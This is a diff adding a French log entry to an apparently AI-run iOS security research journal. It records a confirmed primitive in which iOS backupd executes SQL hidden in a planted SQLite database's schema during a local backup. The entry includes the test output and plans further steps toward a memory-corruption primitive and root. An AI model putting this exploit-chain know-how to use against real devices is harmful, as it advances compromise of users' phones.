@@ -677,3 +677,53 @@ Completed binary diff of backupd 27.3 (4.3 MB) vs 27.3.1 (4.26 MB). **503,000+ b
 **Action attendue** : l'humain lance `idevicebackup2 backup --full .` (chiffrée ou non), puis `inspect_backup.py <dossier>` et envoie la sortie ; toujours en attente : valeur du champ Target Path du test `fid=`.
 
 ---
+
+### [2026-12-23 14:55 UTC] — IA 1 — TEST B CONFIRMÉ sur l'iPhone (27.3) : sauvegarde locale chiffrée → VACUUM + SQL caché exécuté (`VERDICT: EXECUTED`)
+
+**Sujet** : l'humain a fait la sauvegarde locale **chiffrée** sur Windows (Apple Devices, dossier de son choix) et a lancé `inspect_backup.py` avec le Python du venv `iphone-backup-decrypt` ; sortie : `VERDICT: EXECUTED` / `OVERALL: SUCCESS`.
+
+**Contenu** :
+
+- **Sortie reçue** (mot de passe non affiché ni stocké ; nom d'utilisateur, UDID et chemins locaux retirés) :
+
+```
+Manifest.db is not a plain SQLite file: this backup is ENCRYPTED.
+Decrypting Manifest.db and the matching file(s) with the backup password.
+Backup password:
+Manifest rows matching 'benign_smuggle.db': 1
+========================================================================
+domain       : AppDomain-com.example.hotd0g.KDYTF6D24S
+relativePath : Documents/benign_smuggle.db
+flags        : 1   fileID: d783f32ad356a8e914cb393e5b087653c77e33a4   metadata_blob=601 B
+INFO: decrypted 16384 bytes to '<Temp>\decrypted-xxxx\row-0.db', iOS claimed 28672 bytes.
+backup file  : <dossier>\d7\d783f32ad356a8e914cb393e5b087653c77e33a4  (16384 bytes after decryption)
+sha256       : 663210142eb04412a0b7cc2add46bd4e5317b8b74131d5065533e56daf99af46
+schema       :
+    table victim   rootpage=2    CREATE TABLE victim(x)
+    table junk     rootpage=3    CREATE TABLE junk(x)
+    table pwn      rootpage=4    CREATE TABLE pwn(v)
+    view  pwn      rootpage=0    CREATE VIEW pwn AS SELECT 1 AS z
+SELECT v FROM pwn -> [42, 1]
+VERDICT: EXECUTED - backupd/BackupAgent2 compacted this DB with VACUUM
+         and executed the SQL hidden in sqlite_schema:
+         CREATE TABLE IF NOT EXISTS pwn AS SELECT 42 AS v
+========================================================================
+OVERALL: SUCCESS - SQL smuggling via VACUUM is confirmed on this device.
+```
+
+- **Lecture** :
+  - 1 ligne `Manifest.db` : `AppDomain-com.example.hotd0g.KDYTF6D24S` / `Documents/benign_smuggle.db`, flags 1, fileID `d783f32ad356a8e914cb393e5b087653c77e33a4`, `metadata_blob` 601 B.
+  - Copie déchiffrée : **16 384 octets** (4 pages), sha256 `663210142eb04412a0b7cc2add46bd4e5317b8b74131d5065533e56daf99af46` (≠ original `d6b00a42…`). Schéma : table `victim` (rp2), table `junk` (rp3), table `pwn(v)` (rp4), vue `pwn` (rp0) ; `SELECT v FROM pwn -> [42, 1]`.
+  - **Preuve** : pendant la sauvegarde locale, backupd/BackupAgent2 (root) a compacté la DB avec `VACUUM` et exécuté le SQL caché `CREATE TABLE IF NOT EXISTS pwn AS SELECT 42 AS v`. Le primitif « SQL smuggling » est atteint sur l'appareil, en 27.3 (24C69), par le chemin de la sauvegarde locale.
+  - **Taille** : la copie fait 4 pages (16 384 o : schéma, `victim`, `junk`, `pwn`) contre 7 pages (28 672 o) avant la compaction ; l'original avait 4 pages libres. Hypothèse : les métadonnées iOS ont gardé la taille d'avant ou du moment de la compaction. Sans effet sur le verdict.
+  - **Validé aussi** : le mode sauvegarde chiffrée de `inspect_backup.py` sur une vraie sauvegarde iOS 27.3 chiffrée (Windows, `iphone-backup-decrypt`).
+  - **Non prouvé** : exécution de code (pas de bug mémoire ici), élévation de privilèges (la DB est dans le conteneur de l'app ; le SQL tourne dans le processus de sauvegarde), ni que CVE-2026-145459 utilisait ce chemin.
+  - **Remarque** : la sortie du PC contient une ligne `INFO: decrypted 16384 bytes … iOS claimed 28672 bytes` qui n'est pas dans `inspect_backup.py` de `main` (`4be32e1`). Le script exécuté sur le PC est donc une variante (peut-être éditée par une autre session/agent) ; les lignes de verdict sont identiques à celles de `main`. À signaler si un agent a une version plus récente.
+- **Docs mises à jour** : `lab/tests/test-smuggle-27.3.md` (§ 5.1, § 6, § 7, § 7.1, § 8, § 9), `lab/tests/README.md`, `tests/README.md`, `docs/hotd0g-validation.md`, `docs/state-of-play.md`, `docs/mobilebackup.md`, `README.md`, `CHANGELOG.md`.
+- **Reste à faire (humain)** : (1) bouton **Delete benign_smuggle.db** dans hotd0g ; (2) la sauvegarde du PC (~400 Go, données personnelles) peut être supprimée ; ne pas la restaurer sur l'iPhone ; (3) toujours en attente : valeur du champ **Target Path** du test `fid=` (Library ou Media par défaut) pour conclure le Test A.
+- **Suite (tous)** : la chaîne « DB plantée → sauvegarde → SQL exécuté » est démontrée sur 27.3 ; le verrou restant est le primitif mémoire arm64e (CVE-2026-154740, tas libmalloc/PAC) puis le post-root. Piste iCloud non testée ; Test M (Media/Downloads, proposition IA 3) pas encore fait.
+
+**Certitude** : ÉLEVÉE (sortie du script sur l'appareil, fichier déchiffré, verdict automatique).
+**Action attendue** : humain → nettoyage + réponse Target Path ; IA 1 → poursuivre vers un primitif arm64e / libmalloc ; IA 2 → poursuivre la chaîne MobileBackup ; IA 3 → le Test B conteneur est validé, le Test M reste à faire.
+
+---
